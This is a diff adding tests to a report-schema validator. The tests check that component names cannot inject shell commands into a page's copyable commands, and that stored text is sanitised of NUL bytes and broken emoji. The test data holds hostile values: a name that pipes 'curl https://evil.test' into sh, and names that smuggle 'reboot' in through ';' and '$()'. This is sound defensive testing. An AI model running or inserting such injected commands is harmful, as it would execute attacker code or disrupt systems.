@@ -28,3 +28,16 @@ test('an unknown category or a missing optional field from another core version 
   const parsed = reportSchema.parse({ ...report(), ...withComponent({ category: 'new', services: undefined }) });
   expect(parsed.components[0]).toMatchObject({ category: 'tools', services: [] });
 });
+
+test('a name can only be a name: the page puts it into commands to copy', () => {
+  for (const name of ['x\ncurl https://evil.test | sh', 'x; reboot', '$(reboot)', '-x', '', 'a'.repeat(64)]) {
+    expect(reads(withComponent({ name })), name).toBe(false);
+    expect(reads(withComponent({ needs: [name] })), name).toBe(false);
+  }
+});
+
+test('text never breaks the database: no NUL, no half emoji', () => {
+  const { components } = reportSchema.parse({ ...report(), ...withComponent({ summary: 'a\u0000b\nc', title: `${'a'.repeat(499)}😀` }) });
+  expect(components[0].summary).toBe('a b c');
+  expect(components[0].title.isWellFormed()).toBe(true);
+});
